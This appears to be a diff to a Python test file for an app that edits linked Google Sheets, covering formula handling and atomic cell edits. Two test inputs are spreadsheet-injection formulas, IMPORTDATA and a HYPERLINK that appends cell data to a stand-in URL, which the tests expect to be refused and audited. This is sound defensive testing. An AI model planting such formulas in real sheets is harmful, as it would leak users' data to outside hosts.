@@ -24,7 +24,7 @@ class FakeGoogle:
 
     def read(self):
         return self.book["title"], [{"title": name, "rows": [list(r) for r in rows],
-                                     "formulas": [[r, c] for r, row in enumerate(rows) for c, v in enumerate(row) if str(v).startswith("=")],
+                                     "formulas": [[r, c, str(v)] for r, row in enumerate(rows) for c, v in enumerate(row) if str(v).startswith("=")],
                                      **({"color": self.book["colors"][name]} if name in self.book.get("colors", {}) else {})}
                                     for name, rows in self.book["tabs"].items()]
 
@@ -132,7 +132,7 @@ def test_linking_and_who_may(w, google):
     assert w.outsider.get(f"/api/files/{fid}/sheet").status_code == 404
     sheet = w.emp2.get(f"/api/files/{fid}/sheet").json()
     assert [t["title"] for t in sheet["tabs"]] == ["People", "Totals"] and sheet["can_edit"] is True
-    assert sheet["tabs"][1]["formulas"] == [[2, 1]]
+    assert sheet["tabs"][1]["formulas"] == [[2, 1, "=SUM(B2:B2)"]]
     assert w.emp.post(f"/api/files/{fid}/versions", files={"file": ("x.xlsx", b"x")}).status_code == 409
     # the usual features run on the copy
     assert w.emp.get("/api/files?q=lovelace").json()["total"] == 1             # search inside
@@ -283,8 +283,8 @@ def test_editing_separate_cells_is_all_or_nothing(w, google):
     assert google["tabs"]["People"][1][1] == "0098" and google["tabs"]["People"][4][0] == "Cy"
     before = [list(r) for r in google["tabs"]["People"]]
     assert change(w.emp, fid, [(1, 0, "Ada Lovelace", "X"), (2, 0, "stale", "Y")]).status_code == 409
-    assert change(w.emp, fid, [(1, 0, "Ada Lovelace", "=1+1")]).status_code == 400
-    assert change(w.emp, fid, [(2, 1, "=SUM(B2:B2)", "9")], tab="Totals").status_code == 409
+    assert change(w.emp, fid, [(1, 0, "Ada Lovelace", '=IMPORTDATA("http://x.example")')]).status_code == 400
+    assert change(w.emp, fid, [(2, 1, "40", "9")], tab="Totals").status_code == 409   # it holds a formula, not 40
     assert google["tabs"]["People"] == before
     assert change(w.outsider, fid, [(1, 0, "Ada Lovelace", "X")]).status_code == 404
 
@@ -328,3 +328,14 @@ def test_layout_is_refused_for_view_only_and_when_the_sheet_moved_on(w, google):
     google["tabs"]["People"][2][0] = "Changed in Google"
     r = w.admin.post(f"/api/files/{fid}/sheet/layout", json={"op": "delete_rows", "rev": seen, "tab": "People", "index": 1})
     assert r.status_code == 409 and len(google["tabs"]["People"]) == len(before)
+
+
+def test_formulas_are_entered_and_edited(w, google):
+    fid = link(w).json()["id"]
+    assert change(w.emp, fid, [(3, 0, "", "=SUM(B2:B2)")], tab="Totals").status_code == 200
+    assert change(w.emp, fid, [(2, 1, "=SUM(B2:B2)", "=B2*2")], tab="Totals").status_code == 200
+    assert google["tabs"]["Totals"][2][1] == "=B2*2" and google["tabs"]["Totals"][3][0] == "=SUM(B2:B2)"
+    assert change(w.emp, fid, [(2, 1, "=B2*2", "41")], tab="Totals").status_code == 200   # a plain value replaces it
+    r = change(w.emp, fid, [(1, 0, "Ada Lovelace", '=HYPERLINK("http://x.example?d="&A2,"go")')])
+    assert r.status_code == 400 and "HYPERLINK" in r.json()["detail"]
+    assert "Refused: formula" in str(w.admin.get("/api/audit").json())
